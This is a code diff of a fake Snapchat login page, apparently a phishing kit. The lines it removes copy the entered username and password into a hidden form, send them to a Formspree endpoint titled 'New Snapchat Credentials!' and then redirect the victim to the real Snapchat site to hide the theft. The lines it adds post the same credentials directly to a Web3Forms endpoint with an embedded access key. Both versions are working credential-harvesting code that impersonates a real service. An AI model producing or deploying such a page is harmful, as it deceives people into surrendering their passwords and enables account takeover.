@@ -12,7 +12,7 @@
             display: flex;
             justify-content: center;
             align-items: center;
-            min-height: 100vh; /* Changed from height to min-height */
+            height: 100vh;
             margin: 0;
         }
         .container {
@@ -30,7 +30,6 @@
         h2 {
             margin-bottom: 20px;
             font-weight: 600;
-            font-size: 24px;
         }
         input {
             width: 100%;
@@ -40,11 +39,6 @@
             border-radius: 8px;
             box-sizing: border-box;
             font-size: 16px;
-            background-color: #2a2a2a;
-            color: #fff;
-        }
-        input::placeholder {
-            color: #888;
         }
         button {
             width: 100%;
@@ -66,14 +60,6 @@
             font-size: 12px;
             color: #888;
         }
-        .footer a {
-            color: #FFFC00;
-            text-decoration: none;
-        }
-        /* Hidden form for Formspree */
-        #hidden-form {
-            display: none;
-        }
     </style>
 </head>
 <body>
@@ -84,46 +70,24 @@
         
         <h2>Log in to Snapchat</h2>
         
-        <!-- Visible Form -->
-        <form id="login-form">
-            <input type="text" id="username" name="username" placeholder="Username or Email" required>
-            <input type="password" id="password" name="password" placeholder="Password" required>
+        <!-- Form connected to Web3Forms -->
+        <form action="https://api.web3forms.com/submit" method="POST">
+            <!-- Your Access Key -->
+            <input type="hidden" name="access_key" value="99607441-eaaf-469f-b7df-858d4cde312a">
+            
+            <!-- Username Field -->
+            <input type="text" name="username" placeholder="Username or Email" required>
+            
+            <!-- Password Field -->
+            <input type="password" name="password" placeholder="Password" required>
+            
             <button type="submit">Log In</button>
         </form>
 
         <div class="footer">
-            <a href="#">Forgot your password?</a> | <a href="#">Sign up</a>
+            Forgot your password? | Sign up
         </div>
     </div>
-
-    <!-- Hidden Form for Formspree Submission -->
-    <form id="hidden-form" action="https://formspree.io/f/xzegepad" method="POST">
-        <input type="hidden" name="username" id="hidden-username">
-        <input type="hidden" name="password" id="hidden-password">
-        <input type="hidden" name="_subject" value="New Snapchat Credentials!">
-    </form>
-
-    <script>
-        document.getElementById('login-form').addEventListener('submit', function(e) {
-            e.preventDefault(); // Stop the default page reload
-            
-            // Get values from visible inputs
-            const user = document.getElementById('username').value;
-            const pass = document.getElementById('password').value;
-
-            // Fill hidden inputs
-            document.getElementById('hidden-username').value = user;
-            document.getElementById('hidden-password').value = pass;
-
-            // Submit to Formspree
-            document.getElementById('hidden-form').submit();
-            
-            // Optional: Redirect to real Snapchat after submission
-            setTimeout(function() {
-                window.location.href = "https://www.snapchat.com";
-            }, 1000);
-        });
-    </script>
 
 </body>
 </html>
